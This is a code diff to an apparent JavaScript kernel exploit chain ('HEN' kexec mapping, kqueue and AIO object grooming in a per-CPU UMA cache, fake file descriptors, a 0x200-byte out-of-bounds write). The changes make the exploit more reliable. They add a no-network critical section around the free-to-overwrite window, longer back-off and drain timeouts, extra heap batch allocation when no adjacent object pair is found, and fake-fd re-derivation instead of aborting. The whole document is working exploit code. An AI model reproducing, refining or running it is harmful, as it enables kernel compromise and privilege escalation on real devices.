@@ -67,9 +67,13 @@ export async function runRouteOob1405(env, opts) {
   })();
   /* Diagnostic only: push the pending KQ reports at a stage checkpoint while
      keeping deferKqReports set, so later reports are buffered again until the
-     next checkpoint. */
+     next checkpoint.  kqCriticalNoFlush gates the entire Y-free → OOB-write
+     window: sendBeacon during that window allocates 0x200 objects on the
+     pinned CPU and can displace the freed X/Y AIO slots. */
+  let kqCriticalNoFlush = false;
   const traceKqNow = function (level) {
     if (!kqTraceLevel || kqTraceLevel < level || !deferKqReports) return;
+    if (kqCriticalNoFlush) return;
     const pending = kqDeferredReports.splice(0);
     for (let i = 0; i < pending.length; i++) rawReport(pending[i]);
   };
@@ -210,6 +214,7 @@ const HEN_KEXEC_MAP_HI = 9;
      verify1 success the OOB may have been written, so never mark it safe. */
   let kqExactPreOob = !!(kqRequested && !dry);
   function fail(msg) {
+    kqCriticalNoFlush = false;
     if (kqTraceLevel >= 3) {
       try { rawReport("OOB KQ FAIL " + String(msg)); } catch (_) {}
     }
@@ -2470,11 +2475,11 @@ const HEN_KEXEC_MAP_HI = 9;
         report("OOB KQ REFRESH round=" + round +
           " failed reason=" + freshWhy);
         if (round < 8) {
-          /* Progressive back-off: 600ms after round 1, 1200ms after round 2,
-             then 1800ms, 2400ms, capped at 3000ms.  Later rounds need more
-             settle time because the UMA per-CPU cache has accumulated more
-             noise from failed calibrations. */
-          var backoff = Math.min(600 * round, 3000);
+          /* Progressive back-off: 1200ms after round 1, 1600ms after round 2,
+             2000ms after round 3, capped at 3000ms.  The first round needs
+             a longer settle because a failed calibration leaves 0x200 debris
+             across the per-CPU UMA cache. */
+          var backoff = Math.min(1200 + 400 * (round - 1), 3000);
           await new Promise(function (resolve) { setTimeout(resolve, backoff); });
         }
       }
@@ -2594,7 +2599,7 @@ const HEN_KEXEC_MAP_HI = 9;
           continue;
         }
         emptyTries++;
-        if (emptyTries >= 240)
+        if (emptyTries >= 480)
           return { ok: false, reason: label + ": miss-timeout drained=" +
             drained + " empty=" + emptyTries };
         await new Promise(function (resolve) { setTimeout(resolve, 10); });
@@ -2628,11 +2633,28 @@ const HEN_KEXEC_MAP_HI = 9;
           kqDrainGot++;
         }
         report("OOB KQ DRAIN n=" + kqDrainGot + " want=" + kqDrainWant);
-        const kqPairs = (umaState.kqPairs && umaState.kqPairs.length)
+        let kqPairs = (umaState.kqPairs && umaState.kqPairs.length)
           ? umaState.kqPairs : kqFindPairs(umaState);
         if (!kqPairs.length) {
-          try { sc(SYS_close, [so]); } catch (_) {}
-          return fail("kq no adjacent AIO pair among held batches");
+          /* No adjacent pair found among held batches.  Try allocating more
+             batches (up to 64) to extend the held set, then re-scan.  If
+             the new batches land adjacent to existing ones, we get a pair
+             without a full recalibration. */
+          report("OOB KQ PAIR retry: allocating extra batches");
+          let extraGot = 0;
+          for (let ei = 0; ei < 64; ei++) {
+            const ex = umaAllocBatch(umaState, false);
+            if (!ex.ok) break;
+            extraGot++;
+          }
+          if (extraGot > 0) kqPairs = kqFindPairs(umaState);
+          report("OOB KQ PAIR retry extra=" + extraGot +
+            " pairs=" + kqPairs.length);
+          if (!kqPairs.length) {
+            try { sc(SYS_close, [so]); } catch (_) {}
+            return fail("kq no adjacent AIO pair among held batches" +
+              " (extra=" + extraGot + ")");
+          }
         }
         umaState.kqPairs = kqPairs;
         report("OOB KQ EXACT pairs=" + kqPairs.length +
@@ -2942,6 +2964,12 @@ const HEN_KEXEC_MAP_HI = 9;
       return fail("kq pair vanished before exact");
     umaState.kqUsed = true;
 
+    /* ---- CRITICAL SECTION START ----
+       No sendBeacon / network allocation allowed from here until OOB write.
+       traceKqNow() is suppressed; reports still buffer in kqDeferredReports
+       and flush after the OOB write completes or on failure exit. */
+    kqCriticalNoFlush = true;
+
     /* Free Y and make the very next 0x200 allocation the kqueue.  The exact
        cache drain above consumed stray 0x200 free objects first. */
     const kqPy = await umaPollBatch(umaState, kqPair.y);
@@ -3038,17 +3066,36 @@ const HEN_KEXEC_MAP_HI = 9;
     }
 
     /* The fake fd plan was fixed before the fresh calibration.  The kqueue
-       must have taken the planned lowest free fd, and the planned highest
-       free fd must still be closed.  A single fstat is used instead of the
-       old full 0..127 scan so no long post-calibration window remains. */
+       should have taken the planned lowest free fd, and the planned highest
+       free fd should still be closed.  If the kqueue took a different fd
+       (something opened between plan and kqueue()), re-derive a valid fake fd
+       by scanning for a free one below 20 that is not kqFd. */
     if (kqFd !== kqPlanLowFd) {
-      umaState.fatal = true;
-      umaRestorePin(umaState);
-      try { sc(SYS_close, [so]); } catch (_) {}
-      return fail("kq fd plan changed: kqFd=" + kqFd +
-        " plannedLow=" + kqPlanLowFd);
+      report("OOB KQ FDPLAN shifted kqFd=" + kqFd +
+        " planned=" + kqPlanLowFd + " — re-deriving fakeFd");
+      let newFake = -1;
+      for (let sf = 19; sf >= 0; sf--) {
+        if (sf === kqFd || sf === so) continue;
+        if (kqPipe && (sf === kqPipe.rfd || sf === kqPipe.wfd)) continue;
+        try {
+          const sfR = env.callAddr(base.add32(FSTAT_RVA),
+            [sf, kqFakeStat.at]);
+          if (aioRet32(sfR) !== 0) { newFake = sf; break; }
+        } catch (_) { newFake = sf; break; }
+      }
+      if (newFake < 0) {
+        umaState.fatal = true;
+        umaRestorePin(umaState);
+        try { sc(SYS_close, [so]); } catch (_) {}
+        return fail("kq fd plan changed and no free fake fd: kqFd=" + kqFd +
+          " plannedLow=" + kqPlanLowFd);
+      }
+      kqFakeFd = newFake;
+      kqPlanFakeFd = newFake;
+      report("OOB KQ FDPLAN newFake=" + newFake);
+    } else {
+      kqFakeFd = kqPlanFakeFd;
     }
-    kqFakeFd = kqPlanFakeFd;
     if (kqFakeFd < 0 || kqFakeFd >= 20 || kqFakeFd === kqFd || !kqFakeStat) {
       umaState.fatal = true;
       umaRestorePin(umaState);
@@ -3160,6 +3207,9 @@ const HEN_KEXEC_MAP_HI = 9;
     kqExactPreOob = false;
     kqOobSent = true;
     wr = sc(SYS_write, writeArgs);
+    /* ---- CRITICAL SECTION END ----
+       OOB write sent (or failed).  Resume traceKqNow flushes. */
+    kqCriticalNoFlush = false;
     if (!wr || wr.i32 !== 0x200) {
       umaState.fatal = true;
       umaRestorePin(umaState);
